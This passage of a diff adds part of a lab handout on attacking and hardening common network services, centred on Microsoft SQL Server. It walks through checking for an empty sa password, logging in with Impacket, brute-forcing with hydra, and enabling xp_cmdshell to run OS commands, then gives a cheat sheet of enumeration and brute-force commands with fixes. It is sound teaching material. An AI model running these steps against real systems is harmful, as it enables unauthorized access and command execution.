+  <li>Enterprise systems that sit next to Active Directory.</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>sa with a weak or blank password</b>: full control of the server.</li>
+  <li><b>Mixed authentication mode</b>: SQL logins are accepted from the network, which opens brute-force attacks.</li>
+  <li><b>xp_cmdshell enabled</b>: lets a SQL admin run operating system commands. This turns a database login into a shell.</li>
+  <li><b>SQL Browser exposed</b> (UDP 1434): reveals instance names and ports to anyone.</li>
+  <li><b>Service running as a high-privilege account</b>: a database compromise becomes a server compromise.</li>
+  <li><b>Unpatched versions</b>.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Disable or rename <code>sa</code>, use Windows authentication only, keep <code>xp_cmdshell</code> off, firewall TCP 1433 and UDP 1434, and run the service as a low-privilege account.</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: check the instance and whether <code>sa</code> has an empty password.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -p1433 --script ms-sql-info,ms-sql-empty-password,ms-sql-ntlm-info 10.129.42.253</code></pre>
+
+<p><b>Step 2: log in with the Impacket client.</b></p>
+<pre><code><span class="p">user@lab:~$</span> impacket-mssqlclient sa:'Password123'@10.129.42.253
+<span class="p">user@lab:~$</span> impacket-mssqlclient -windows-auth 'DOMAIN/bob:Password123'@10.129.42.253</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>sa:…@host</code></td><td>SQL login: username, password, then the target</td></tr>
+  <tr><td><code>-windows-auth</code></td><td>Log in with a Windows (domain) account instead</td></tr>
+</table>
+
+<p><b>Step 3: brute-force if needed.</b></p>
+<pre><code><span class="p">user@lab:~$</span> hydra -l sa -P passwords.txt mssql://10.129.42.253 -t 4</code></pre>
+
+<p><b>Step 4: check your privileges and look around.</b></p>
+<pre><code>SQL&gt; <span class="p">SELECT @@version;</span>                    <span class="c"># SQL Server version</span>
+SQL&gt; <span class="p">SELECT name FROM sys.databases;</span>      <span class="c"># list databases</span>
+SQL&gt; <span class="p">SELECT IS_SRVROLEMEMBER('sysadmin');</span> <span class="c"># 1 = you are a sysadmin, 0 = no</span></code></pre>
+
+<p><b>Step 5 (only if you are sysadmin): enable command execution.</b> <code>xp_cmdshell</code> is off by default. A sysadmin can turn it on, then run OS commands from SQL. This is why it must stay disabled in production.</p>
+<pre><code>SQL&gt; <span class="p">EXEC sp_configure 'show advanced options', 1;</span>
+SQL&gt; <span class="p">RECONFIGURE;</span>
+SQL&gt; <span class="p">EXEC sp_configure 'xp_cmdshell', 1;</span>
+SQL&gt; <span class="p">RECONFIGURE;</span>
+SQL&gt; <span class="p">EXEC xp_cmdshell 'whoami';</span>        <span class="c"># shows which account the server runs as</span></code></pre>
+<table>
+  <tr><th>Statement</th><th>Meaning</th></tr>
+  <tr><td><code>sp_configure 'show advanced options', 1</code></td><td>Unlocks advanced server settings</td></tr>
+  <tr><td><code>sp_configure 'xp_cmdshell', 1</code></td><td>Enables the command-execution feature</td></tr>
+  <tr><td><code>RECONFIGURE</code></td><td>Applies the setting change</td></tr>
+  <tr><td><code>EXEC xp_cmdshell 'cmd'</code></td><td>Runs an OS command on the server</td></tr>
+</table>
+<div class="note"><span class="lbl">The lesson</span>One weak <code>sa</code> password becomes a database admin, which becomes an OS shell. Each small misconfiguration chains into the next.</div>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="cheat" class="pb"><span class="num">08</span>Cheat Sheet</h2>
+
+<h3>Protocols at a glance</h3>
+<table>
+  <tr><th>Protocol</th><th>Port</th><th>Find it</th><th>Test login</th><th>Fix</th></tr>
+  <tr><td><b>FTP</b></td><td>21 TCP</td><td><code>nmap -p21 --script ftp-anon</code></td><td><code>ftp &lt;ip&gt;</code>, <code>anonymous</code></td><td>No anonymous, use SFTP</td></tr>
+  <tr><td><b>SMB</b></td><td>445 TCP</td><td><code>nmap -p445 --script smb-protocols</code></td><td><code>smbclient -N -L //&lt;ip&gt;</code></td><td>Disable SMBv1, require signing</td></tr>
+  <tr><td><b>SNMP</b></td><td>161 UDP</td><td><code>nmap -sU -p161</code></td><td><code>onesixtyone -c list &lt;ip&gt;</code></td><td>SNMPv3, change defaults</td></tr>
+  <tr><td><b>Telnet</b></td><td>23 TCP</td><td><code>nmap -p23</code></td><td><code>telnet &lt;ip&gt; 23</code></td><td>Disable, use SSH</td></tr>
+  <tr><td><b>SSH</b></td><td>22 TCP</td><td><code>nmap -p22 --script ssh-auth-methods</code></td><td><code>ssh user@&lt;ip&gt;</code></td><td>Keys only, no root login</td></tr>
+  <tr><td><b>MySQL</b></td><td>3306 TCP</td><td><code>nmap -p3306 --script mysql-empty-password</code></td><td><code>mysql -h &lt;ip&gt; -u root</code></td><td>No empty root, bind to 127.0.0.1</td></tr>
+  <tr><td><b>MSSQL</b></td><td>1433 TCP</td><td><code>nmap -p1433 --script ms-sql-info</code></td><td><code>impacket-mssqlclient sa:pass@&lt;ip&gt;</code></td><td>Disable sa, xp_cmdshell off</td></tr>
+</table>
+
+<h3>Commands used in this handout</h3>
+<table>
+  <tr><th>Command</th><th>Purpose</th></tr>
+  <tr><td><code>nmap -sV -p&lt;port&gt; &lt;ip&gt;</code></td><td>Confirm a service and its version</td></tr>
+  <tr><td><code>sudo nmap -sU -p161 &lt;ip&gt;</code></td><td>Scan a UDP port (SNMP)</td></tr>
+  <tr><td><code>nmap --script &lt;name&gt; &lt;ip&gt;</code></td><td>Run a specific Nmap check</td></tr>
+  <tr><td><code>nc -nv &lt;ip&gt; &lt;port&gt;</code></td><td>Grab a banner, talk to a port as text</td></tr>
+  <tr><td><code>ftp &lt;ip&gt;</code></td><td>Interactive FTP session</td></tr>
+  <tr><td><code>smbclient -N -L //&lt;ip&gt;</code></td><td>List SMB shares with no password</td></tr>
+  <tr><td><code>smbclient -U user //&lt;ip&gt;/share</code></td><td>Open an SMB share with credentials</td></tr>
+  <tr><td><code>nxc smb &lt;ip&gt; -u user -p pass --shares</code></td><td>Check SMB access and shares (NetExec)</td></tr>
+  <tr><td><code>enum4linux-ng -A &lt;ip&gt;</code></td><td>Enumerate SMB users, shares and policies</td></tr>
+  <tr><td><code>onesixtyone -c list &lt;ip&gt;</code></td><td>Guess SNMP community strings</td></tr>
+  <tr><td><code>snmpwalk -v2c -c public &lt;ip&gt;</code></td><td>Dump all SNMP values</td></tr>
+  <tr><td><code>telnet &lt;ip&gt; 23</code></td><td>Manual Telnet login</td></tr>
+  <tr><td><code>tcpdump -i tun0 -A 'port 23'</code></td><td>Show cleartext Telnet traffic</td></tr>
+  <tr><td><code>ssh-audit &lt;ip&gt;</code></td><td>Audit SSH algorithms and version</td></tr>
+  <tr><td><code>chmod 600 key &amp;&amp; ssh -i key user@&lt;ip&gt;</code></td><td>Log in with a private key</td></tr>
+  <tr><td><code>mysql -h &lt;ip&gt; -u root [-p]</code></td><td>Connect to MySQL (no -p = empty password)</td></tr>
+  <tr><td><code>impacket-mssqlclient user:pass@&lt;ip&gt;</code></td><td>Connect to MSSQL</td></tr>
+  <tr><td><code>hydra -L users -P pass &lt;proto&gt;://&lt;ip&gt; -t 4</code></td><td>Brute-force a login (FTP, SSH, Telnet, MySQL, MSSQL)</td></tr>
+</table>
+
+<h3>Practice next</h3>
+<ul>
+  <li>Hack The Box Academy: <i>Footprinting</i> module (covers FTP, SMB, SNMP, MySQL, MSSQL)</li>
+  <li>TryHackMe: <i>Nmap</i> and <i>Protocols</i> rooms for hands-on labs</li>
+  <li>Set up two VMs on your lab network and try a misconfiguration on purpose, then fix it</li>
+</ul>
+
+<footer>Common network protocols · Lab material. Only use these commands on systems you are authorized to test.</footer>
+</main>
+</body>
+</html>
